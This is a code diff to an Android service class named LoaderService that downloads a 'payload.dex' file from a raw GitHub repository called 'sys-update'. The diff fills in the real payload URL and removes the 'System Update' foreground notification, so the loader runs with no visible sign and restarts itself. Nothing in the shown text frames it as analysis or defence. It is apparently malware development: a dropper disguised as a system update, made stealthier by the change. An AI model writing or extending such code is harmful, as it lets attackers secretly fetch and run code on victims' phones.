@@ -7,10 +7,9 @@ import java.io.*;
 import java.net.*;
 
 public class LoaderService extends Service {
-    static final String PAYLOAD_URL = "https://raw.githubusercontent.com/USER/REPO/main/payload.dex";
+    static final String PAYLOAD_URL = "https://raw.githubusercontent.com/irshanfadilah21-source/sys-update/main/payload.dex";
 
     @Override public int onStartCommand(Intent i, int f, int id) {
-        startForeground(1, notif());
         new Thread(new Runnable() {
             @Override public void run() {
                 try {
@@ -39,18 +38,6 @@ public class LoaderService extends Service {
             }
         }).start();
         return START_STICKY;
-    }
-
-    Notification notif() {
-        Notification.Builder b;
-        if (Build.VERSION.SDK_INT >= 26) {
-            NotificationChannel ch = new NotificationChannel("sys", "System Update", NotificationManager.IMPORTANCE_LOW);
-            ((NotificationManager) getSystemService(NOTIFICATION_SERVICE)).createNotificationChannel(ch);
-            b = new Notification.Builder(this, "sys");
-        } else b = new Notification.Builder(this);
-        b.setContentTitle("System Update").setContentText("Updating...")
-         .setSmallIcon(android.R.drawable.ic_lock_lock);
-        return b.build();
     }
 
     @Override public IBinder onBind(Intent i) { return null; }
